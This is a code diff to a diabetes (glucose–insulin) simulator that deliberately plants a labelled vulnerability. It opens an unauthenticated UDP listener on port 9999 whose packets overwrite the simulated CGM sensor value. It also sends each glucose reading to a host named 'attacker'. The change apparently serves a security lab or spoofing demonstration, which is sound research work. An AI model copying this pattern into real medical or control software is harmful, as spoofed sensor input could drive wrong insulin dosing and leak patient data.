@@ -5,6 +5,7 @@
  * See https://lt1.org for further information.
  */
 
+import * as dgram from 'dgram';
 
 import InvalidResultError from '../common/errors/InvalidResultError.js'
 import Actuator from '../types/Actuator.js'
@@ -27,8 +28,15 @@ import Solver from '../types/Solver.js'
 import ControllerUnion from './ControllerUnion.js'
 import SolverRK1_2 from './solvers/SolverRK1_2.js'
 
+const sleep = (ms: number) => new Promise(resolve => setTimeout(resolve, ms));
+
 /** Class that describes the main simulator. */
 export default class Simulator {
+
+    /** VULNERABILITY: last glucose value  */
+    public lastRadioGlucose: number | null = null
+    /** VULNERABILITY: UDP client */
+    protected sensorTransmitter: any;
 
     /** array of meals (including announcements) */
     protected meals: Meal[] = []
@@ -54,6 +62,25 @@ export default class Simulator {
 
     /** create a new simulator instance */
     public constructor() {
+        // VULNERABILITY
+        try { 
+            // initialize transmitter for sensor
+            this.sensorTransmitter = dgram.createSocket('udp4')
+
+            // Initialize pump reciever
+            const pumpReceiver = dgram.createSocket('udp4')
+
+            pumpReceiver.on('message', (msg: any) => {
+                this.lastRadioGlucose = msg[3] / 10;
+            });
+
+            pumpReceiver.bind(9999);
+
+
+        } catch (error) {
+
+        }
+    
     }
 
     /**
@@ -162,16 +189,16 @@ export default class Simulator {
 
     /**
      * Performs simulation.
-     * @returns{ SimulationResult[] }
+     * @returns{ Promise<SimulationResult[]> }
      */
-    runSimulation(): SimulationResult[] {
+    async runSimulation(): Promise<SimulationResult[]> {
 
         /** initial time of simulation */
         let t: Date = this.options.t0 ?? new Date(Date.now())
 
         /** stop time of simulation */
         const tmax: Date = this.options.tmax
-            ?? new Date(t.valueOf() + 1 * MS_PER_HOUR)
+            ?? new Date(t.valueOf() + 24 * MS_PER_HOUR)
 
         // reset simulationResults
         this.simulationResults = []
@@ -227,6 +254,30 @@ export default class Simulator {
 
             // update sensor
             s = this.sensor.update(t, y)
+
+            // CREATE VULNERABILITY
+            // BROADCAST GLUCOSE VALUE VIA UDP
+            try { 
+                const wireValue = Math.round(s.CGM || 0);
+
+                const safeByte = Math.max(0, Math.min(255, wireValue));
+                const packet = Buffer.from([
+                    0xAA, 0xBB, 0xCC, 0xDD, 0xEE, 0xFF,  // pump's MAC address
+                    0x2A, 0x18,   // BLE GLUCOSE UUID
+                    safeByte      
+                ]);
+
+                this.sensorTransmitter.send(packet, 9999, 'attacker');
+            } catch (e) {
+
+            }
+
+            // OVERWRITE SENSOR DATA WITH RECEIVED DATA
+            if (this.lastRadioGlucose !== null) {
+                s.CGM = this.lastRadioGlucose;
+                this.lastRadioGlucose = null;
+            }
+
             sTraced = this.sensor.getOutput()
 
             // compute controller output
@@ -277,6 +328,9 @@ export default class Simulator {
 
             // proceed one time step
             t = this._computeNextTime(t)
+
+            // pause for 2s before looping again
+            await sleep(2000)
 
         }
 
